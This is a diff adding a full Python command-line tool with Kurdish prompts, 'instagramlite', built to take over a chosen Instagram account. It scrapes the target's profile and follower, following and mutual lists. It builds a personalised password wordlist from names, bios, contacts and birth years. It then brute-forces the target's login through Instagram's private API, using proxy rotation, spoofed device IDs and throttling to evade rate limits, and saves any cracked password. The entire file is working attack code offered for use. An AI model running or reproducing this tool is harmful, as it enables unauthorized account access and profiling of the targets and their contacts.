@@ -1,0 +1,541 @@
+#!/usr/bin/env python3
+"""
+instagramlite — CLIـی interactive
+  python instagramlite.py
+"""
+
+import json, os, random, re, sys, threading, time, unicodedata, uuid
+from concurrent.futures import ThreadPoolExecutor
+from pathlib import Path
+
+ROOT = Path("data")
+ROOT.mkdir(exist_ok=True)
+SESSION_FILE = ROOT / ".session"
+MIN_LEN, MAX_LEN = 6, 30
+CORE = ("123", "1234", "12345", "123456")
+
+STOP = {"the","and","of","for","with","from","this","that","you","your","are",
+        "insta","instagram","official","real","my","me","about","life",
+        "love","follow","dm","link","bio","http","https","www","com","net"}
+LEET = {"a":"4","e":"3","i":"1","o":"0","s":"5","t":"7","g":"9","b":"8"}
+SUFFIX = ["", "123", "1234", "12345", "123456", "1", "12", "1234567", "0",
+          "01", "07", "007", "69", "99", "111", "321", "!", "!!", "@", "_", "."]
+UA = ("Instagram 269.0.0.18.75 Android (30/11; 320dpi; 720x1467; samsung; "
+      "SM-A013G; a3core; qcom; en_US; 440353357")
+
+C = sys.stdout.isatty()
+def cl(c, s): return f"\033[{c}m{s}\033[0m" if C else s
+def ok(s):   print(cl("92", "  [✓] " + s))
+def err(s):  print(cl("91", "  [x] " + s))
+def warn(s): print(cl("93", "  [!] " + s))
+def inf(s):  print(cl("96", "  [i] " + s))
+def dim(s):  print(cl("90", "      " + s))
+def line():  print(cl("90", "  " + "─" * 56))
+def head(t):
+    print()
+    print(cl("1;36", "  " + t))
+    line()
+
+
+def ask(prompt, default=None):
+    p = f"  {prompt}"
+    if default:
+        p += cl("90", f" [{default}]")
+    p += ": "
+    v = input(p).strip()
+    if not v and default is not None:
+        return default
+    return v
+
+
+def ask_int(prompt, default):
+    while True:
+        v = ask(prompt, str(default))
+        try:
+            return int(v)
+        except ValueError:
+            err("ژمارە بنووسە")
+
+
+def ask_yes(prompt, default="y"):
+    return ask(prompt + " (y/n)", default).lower().startswith("y")
+
+
+def tdir(t):
+    d = ROOT / t.lower().lstrip("@")
+    d.mkdir(parents=True, exist_ok=True)
+    return d
+
+
+def valid(pw):
+    pw = unicodedata.normalize("NFKD", pw)
+    pw = "".join(c for c in pw if ord(c) < 128)
+    pw = re.sub(r"[^A-Za-z0-9._!@#$%&*\-]", "", pw)
+    return pw if MIN_LEN <= len(pw) <= MAX_LEN else None
+
+
+def tokens(txt, n=3):
+    return [w.strip("._-") for w in re.split(r"[^0-9A-Za-z]+", txt or "")
+            if len(w.strip("._-")) >= n and w.lower() not in STOP]
+
+
+# =========================================================================== #
+class App:
+    def __init__(self):
+        self.cl = None
+        self.target = None
+        self.uid = None
+
+    # ---------------------------------------------------------------- login --
+    def login(self):
+        from instagrapi import Client
+
+        head("لۆگین")
+        sid = None
+        if SESSION_FILE.exists():
+            old = SESSION_FILE.read_text().strip()
+            dim("sessionـێکی پاشەکەوتکراو هەیە: " + old[:24] + "...")
+            if ask_yes("بیبەکاربهێنمەوە؟"):
+                sid = old
+
+        if not sid:
+            print()
+            dim("چۆن کوکی وەربگریت:")
+            dim("  ١. لە براوزەرەکەت بچۆ ژوورەوەی instagram.com")
+            dim("  ٢. F12 → Application → Cookies → https://www.instagram.com")
+            dim("  ٣. نرخی 'sessionid' کۆپی بکە")
+            print()
+            sid = ask("sessionid")
+            if not sid:
+                err("sessionid پێویستە")
+                return False
+
+        self.cl = Client()
+        self.cl.delay_range = [2, 6]
+        try:
+            self.cl.login_by_sessionid(sid)
+            me = self.cl.account_info()
+        except Exception as e:
+            err(f"لۆگین سەرنەکەوت: {type(e).__name__}")
+            if SESSION_FILE.exists():
+                SESSION_FILE.unlink()
+                dim("sessionـە پاشەکەوتکراوەکە سڕایەوە")
+            return False
+
+        SESSION_FILE.write_text(sid)
+        try:
+            os.chmod(SESSION_FILE, 0o600)
+        except OSError:
+            pass
+        ok(f"لۆگین وەک @{me.username} ({me.follower_count} follower)")
+        return True
+
+    # ----------------------------------------------------------------- dump --
+    def paginate(self, uid, kind):
+        users, max_id = {}, None
+        while True:
+            params = {"count": 200, "rank_token": getattr(self.cl, "rank_token", ""),
+                      "search_query": ""}
+            if max_id:
+                params["max_id"] = max_id
+            res = self.cl.private_request(f"friendships/{uid}/{kind}/", params=params)
+            batch = res.get("users") or []
+            for u in batch:
+                users[str(u["pk"])] = u
+            print(cl("90", f"\r      {kind}: {len(users)} ..."), end="", flush=True)
+            max_id = res.get("next_max_id")
+            if not max_id or not batch:
+                break
+            time.sleep(random.uniform(3, 7))
+        print("\r" + " " * 50 + "\r", end="")
+        return users
+
+    def do_dump(self):
+        head("dump")
+        name = ask("usernameـی target")
+        if not name:
+            return
+        try:
+            uid = self.cl.user_id_from_username(name)
+        except Exception as e:
+            err(f"target نەدۆزرایەوە ({type(e).__name__})")
+            return
+
+        try:
+            info = self.cl.user_info(uid)
+        except Exception as e:
+            err(f"زانیاری نەهات ({type(e).__name__})")
+            return
+
+        print()
+        print(f"    @{info.username}")
+        print(f"    ناو: {info.full_name or '—'}")
+        print(f"    follower: {info.follower_count}   following: {info.following_count}")
+        print(f"    private: {'بەڵێ' if info.is_private else 'نەخێر'}")
+        if info.biography:
+            dim(info.biography.replace("\n", " ")[:90])
+        print()
+
+        if info.is_private and not info.followed_by_viewer:
+            warn("ئەم ئەکاونتە privateـە و تۆ followerـی نیت — dump بەتاڵ دەبێتەوە")
+        if not ask_yes("دەست بە dump بکەم؟"):
+            return
+
+        self.target, self.uid = info.username, uid
+        d = tdir(self.target)
+        (d / "profile.json").write_text(json.dumps({
+            "pk": uid, "username": info.username, "full_name": info.full_name,
+            "biography": info.biography, "external_url": info.external_url,
+            "is_private": info.is_private, "follower_count": info.follower_count,
+            "following_count": info.following_count,
+        }, ensure_ascii=False, indent=2))
+
+        try:
+            print(cl("90", "      follower دەکێشرێت..."))
+            fw = self.paginate(uid, "followers")
+            ok(f"followers: {len(fw)}")
+            time.sleep(random.uniform(20, 35))
+            print(cl("90", "      following دەکێشرێت..."))
+            fg = self.paginate(uid, "following")
+            ok(f"following: {len(fg)}")
+        except KeyboardInterrupt:
+            err("dump پچڕا")
+            return
+        except Exception as e:
+            err(f"dump شکا: {type(e).__name__} — {e}")
+            return
+
+        def save(users, n):
+            rows = [{"pk": k, "username": u.get("username"),
+                     "full_name": u.get("full_name"),
+                     "is_private": u.get("is_private")} for k, u in users.items()]
+            (d / f"{n}.json").write_text(json.dumps(rows, ensure_ascii=False, indent=2))
+            (d / f"{n}.txt").write_text("\n".join(r["username"] or "" for r in rows))
+
+        save(fw, "followers")
+        save(fg, "following")
+        mutual = set(fw) & set(fg)
+        (d / "mutual.json").write_text(json.dumps(
+            [{"pk": k, "username": fw[k].get("username"),
+              "full_name": fw[k].get("full_name")} for k in mutual],
+            ensure_ascii=False, indent=2))
+        ok(f"mutual: {len(mutual)}")
+        ok(f"پاشەکەوتکرا لە {d}")
+
+        if ask_yes("ئێستا wordlist دروست بکەم؟"):
+            self.do_wordlist()
+
+    # -------------------------------------------------------------- wordlist --
+    def build(self, relations=400, extra=None, years=(1985, 2008), known=None, top=None):
+        d = tdir(self.target)
+        prof = json.loads((d / "profile.json").read_text())
+        scored = []
+
+        for w in tokens(prof["username"]):
+            scored.append((100, w))
+        for w in tokens(prof["full_name"]):
+            scored.append((95, w))
+        for w in tokens(prof["biography"], 4):
+            scored.append((70, w))
+        for w in tokens(prof.get("external_url") or "", 4):
+            scored.append((55, w))
+
+        if (d / "mutual.json").exists():
+            for u in json.loads((d / "mutual.json").read_text())[:relations]:
+                for w in tokens(u.get("full_name") or ""):
+                    scored.append((85, w))
+                if u.get("username"):
+                    scored.append((80, u["username"].strip("._")))
+
+        for f, sc in (("following", 60), ("followers", 50)):
+            p = d / f"{f}.json"
+            if p.exists():
+                for u in json.loads(p.read_text())[:relations]:
+                    for w in tokens(u.get("full_name") or ""):
+                        scored.append((sc, w))
+                    if u.get("username"):
+                        scored.append((sc - 10, u["username"].strip("._")))
+
+        for e in extra or []:
+            if Path(e).exists():
+                for l in Path(e).read_text().splitlines():
+                    if l.strip():
+                        scored.append((90, l.strip()))
+
+        gen = {}
+        def add(pw, s):
+            p = valid(pw)
+            if p and gen.get(p, -1) < s:
+                gen[p] = s
+
+        # بلۆکی سەرەکی
+        for s, t in scored:
+            if s < 70:
+                continue
+            for suf in CORE:
+                add(t + suf, s + 20)
+                add(t.lower() + suf, s + 20)
+                add(t.capitalize() + suf, s + 19)
+                add(t.upper() + suf, s + 18)
+
+        parts = [w for s, w in scored if s >= 90][:6]
+
+        for s, t in scored:
+            base = [t, t.lower(), t.capitalize(), t.upper()]
+            if "_" in t or "." in t:
+                base += [t.replace("_", ""), t.replace(".", ""),
+                         t.replace("_", "."), t.replace(".", "_")]
+            for b in base:
+                add(b, s)
+                for suf in SUFFIX:
+                    add(b + suf, s - 5)
+            low = t.lower()
+            add("".join(LEET.get(c, c) for c in low), s - 8)
+            for suf in ("1", "123", "!"):
+                add("".join(LEET.get(c, c) for c in low) + suf, s - 8)
+
+        yrs = [str(y) for y in range(years[0], years[1] + 1)]
+        for i, p1 in enumerate(parts):
+            for p2 in parts[i + 1:]:
+                for sep in ("", "_", ".", "-"):
+                    add(f"{p1}{sep}{p2}", 88)
+                    add(f"{p2}{sep}{p1}", 86)
+                for y in yrs:
+                    add(f"{p1}{p2}{y}", 84)
+            for y in yrs:
+                add(f"{p1}{y}", 82)
+
+        kn = set()
+        for k in known or []:
+            kp = Path(k)
+            for f in ([kp] if kp.is_file() else list(kp.rglob("*.txt"))):
+                try:
+                    kn.update(x.strip() for x in f.read_text(errors="ignore").splitlines() if x.strip())
+                except OSError:
+                    pass
+
+        items = [(p, s) for p, s in gen.items() if p not in kn]
+        items.sort(key=lambda kv: (-kv[1], kv[0]))
+        return (items[:top] if top else items), len(kn)
+
+    def do_wordlist(self):
+        if not self.target:
+            err("سەرەتا dump بکە")
+            return
+        head("wordlist")
+        rel = ask_int("چەند هاوڕێ/فۆڵۆوەر بخوێنرێتەوە", 400)
+        yf = ask_int("ساڵی لەدایکبوون لە", 1985)
+        yt = ask_int("بۆ", 2008)
+        extra = []
+        e = ask("فایلی زانیاری کەسی (ئارەزوومەندانە)", "")
+        if e:
+            extra.append(e)
+        known = []
+        k = ask("فایل/بوخچەی ووشەی پێشتر دۆزراوە (ئارەزوومەندانە)", "")
+        if k:
+            known.append(k)
+
+        items, nk = self.build(rel, extra, (yf, yt), known)
+        if nk:
+            dim(f"{nk} ووشەی ناسراو لابرا")
+        if not items:
+            err("هیچ پاڵێوراوێک دروست نەبوو")
+            return
+
+        print()
+        print(f"    {len(items)} پاڵێوراو. ٣٠ـی سەرەتا:")
+        print()
+        for pw, s in items[:30]:
+            print(f"    {cl('90', f'{s:4d}')}  {pw}")
+        print()
+
+        out = tdir(self.target) / "wordlist.txt"
+        out.write_text("\n".join(p for p, _ in items))
+        ok(f"نووسرا لە {out}")
+
+        if ask_yes("ئێستا کراک بکەم؟"):
+            self.do_attack()
+
+    # ---------------------------------------------------------------- attack --
+    def try_login(self, pw, proxy, device, guid):
+        import requests
+        s = requests.Session()
+        s.headers.update({
+            "User-Agent": UA, "X-IG-App-ID": "936619743392459",
+            "X-IG-Capabilities": "3brTvx0=", "X-IG-Connection-Type": "WIFI",
+            "Accept-Language": "en-US",
+            "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+        })
+        if proxy:
+            s.proxies = {"http": proxy, "https": proxy}
+        r = s.post("https://i.instagram.com/api/v1/accounts/login/", timeout=30, data={
+            "username": self.target,
+            "enc_password": f"#PWD_INSTAGRAM_BROWSER:0:{int(time.time())}:{pw}",
+            "device_id": device, "guid": guid, "login_attempt_count": 0,
+        })
+        b = r.text
+        if "logged_in_user" in b or '"user": true' in b:
+            return "OK"
+        if "two_factor_required" in b:
+            return "2FA"
+        if "challenge_required" in b:
+            return "CHALLENGE"
+        if "bad_password" in b or "incorrect" in b:
+            return "BAD"
+        if r.status_code == 429:
+            return "RATE"
+        return "UNKNOWN"
+
+    def do_attack(self):
+        if not self.target:
+            err("سەرەتا target دیاری بکە")
+            return
+        d = tdir(self.target)
+        if not (d / "wordlist.txt").exists():
+            err("wordlist.txt نییە — سەرەتا wordlist دروست بکە")
+            return
+
+        head("کراک")
+        delay = float(ask("delay لە نێوان هەوڵەکان (چرکە)", "4"))
+        threads = ask_int("threads", 1)
+        plist = []
+        pf = ask("فایلی proxy (ئارەزوومەندانە)", "")
+        if pf and Path(pf).exists():
+            plist = [x.strip() for x in Path(pf).read_text().splitlines() if x.strip()]
+            random.shuffle(plist)
+            ok(f"{len(plist)} proxy بارکرا")
+
+        tried_file = d / "tried.txt"
+        tried = set(tried_file.read_text().splitlines()) if tried_file.exists() else set()
+        pws = [p for p in (d / "wordlist.txt").read_text().splitlines()
+               if p and p not in tried]
+        if not pws:
+            ok("هەموو ووشەکان پێشتر تاقیکراونەتەوە")
+            return
+
+        print()
+        print(f"    {len(pws)} ووشە لە خشتەدا ({len(tried)} پێشتر تاقیکراوە)")
+        print("    ٢٠ـی سەرەتا:")
+        for p in pws[:20]:
+            print(cl("90", "      " + p))
+        print()
+        if not ask_yes("دەست پێ بکەم؟"):
+            return
+
+        lock, found, n = threading.Lock(), [], {"i": 0}
+
+        def worker(pw):
+            if found:
+                return
+            dev, guid = "android-" + uuid.uuid4().hex[:16], str(uuid.uuid4())
+            res = "ERR"
+            for _ in range(3):
+                try:
+                    res = self.try_login(pw, plist.pop(0) if plist else None, dev, guid)
+                    break
+                except Exception:
+                    time.sleep(5)
+            with lock:
+                with open(tried_file, "a") as f:
+                    f.write(pw + "\n")
+                n["i"] += 1
+                i = n["i"]
+            mark = {"OK": cl("92", "✓"), "2FA": cl("93", "🔑"),
+                    "CHALLENGE": cl("93", "!"), "BAD": " "}.get(res, "?")
+            print(f"    {mark} [{i}] {pw} {cl('90', res)}")
+            if res in ("OK", "2FA"):
+                found.append(pw)
+                (d / "found.txt").write_text(f"{self.target}:{pw} ({res})\n")
+                print()
+                print(cl("1;92", f"    ★ دۆزرایەوە: {pw}   ({res})"))
+                print()
+            if res in ("CHALLENGE", "RATE"):
+                warn("وەستان بۆ ٩٠ چرکە")
+                time.sleep(90)
+
+        try:
+            with ThreadPoolExecutor(max_workers=threads) as ex:
+                for pw in pws:
+                    ex.submit(worker, pw)
+                    time.sleep(delay + random.uniform(0, 2))
+        except KeyboardInterrupt:
+            err("کراک پچڕا — بە 'resume' دەتوانیت بەردەوام بیت")
+            return
+
+        if found:
+            ok(f"ووشەی نهێنی: {found[0]}")
+        else:
+            warn("هیچ نەگیرا — proxy یان wordlist باشتر بکە")
+
+    # ---------------------------------------------------------------- misc --
+    def results(self):
+        head("ئەنجامەکان")
+        ds = [x for x in ROOT.iterdir() if x.is_dir() and not x.name.startswith(".")]
+        if not ds:
+            dim("هیچ داتایەک نییە")
+            return
+        for x in ds:
+            f = x / "found.txt"
+            status = cl("92", f.read_text().strip()) if f.exists() else cl("90", "—")
+            cnt = len((x / "wordlist.txt").read_text().splitlines()) if (x / "wordlist.txt").exists() else 0
+            print(f"    {x.name:24} wordlist:{cnt:<6} {status}")
+
+    def menu(self):
+        while True:
+            print()
+            line()
+            t = cl("1;97", f" target: @{self.target}") if self.target else cl("90", " target: —")
+            print(t)
+            line()
+            print("    " + cl("96", "1") + "  dump (follower + following)")
+            print("    " + cl("96", "2") + "  دروستکردنی wordlist")
+            print("    " + cl("96", "3") + "  کراک")
+            print("    " + cl("96", "4") + "  هەموو بە خۆکاری")
+            print("    " + cl("96", "5") + "  ئەنجامەکان")
+            print("    " + cl("96", "6") + "  گۆڕینی session")
+            print("    " + cl("96", "0") + "  دەرچوون")
+            print()
+            c = ask("هەڵبژاردە")
+            try:
+                if c == "1": self.do_dump()
+                elif c == "2": self.do_wordlist()
+                elif c == "3": self.do_attack()
+                elif c == "4":
+                    self.do_dump()
+                    if self.target: self.do_wordlist()
+                elif c == "5": self.results()
+                elif c == "6":
+                    self.login()
+                elif c in ("0", "q"):
+                    print()
+                    dim("خوا حافیز")
+                    return
+                else:
+                    warn("هەڵبژاردەی نادروست")
+            except KeyboardInterrupt:
+                print()
+                warn("گەڕایەوە بۆ menu")
+
+
+def main():
+    try:
+        import instagrapi, requests  # noqa
+    except ImportError as e:
+        print(f"\n  پێویستە: pip install instagrapi requests   ({e})\n")
+        sys.exit(1)
+
+    print()
+    print(cl("1;95", "  instagramlite"))
+    print(cl("90", "  follower dump · wordlist · crack"))
+
+    app = App()
+    if not app.login():
+        sys.exit(1)
+    app.menu()
+
+
+if __name__ == "__main__":
+    try:
+        main()
+    except KeyboardInterrupt:
+        print("\n  کۆتایی")
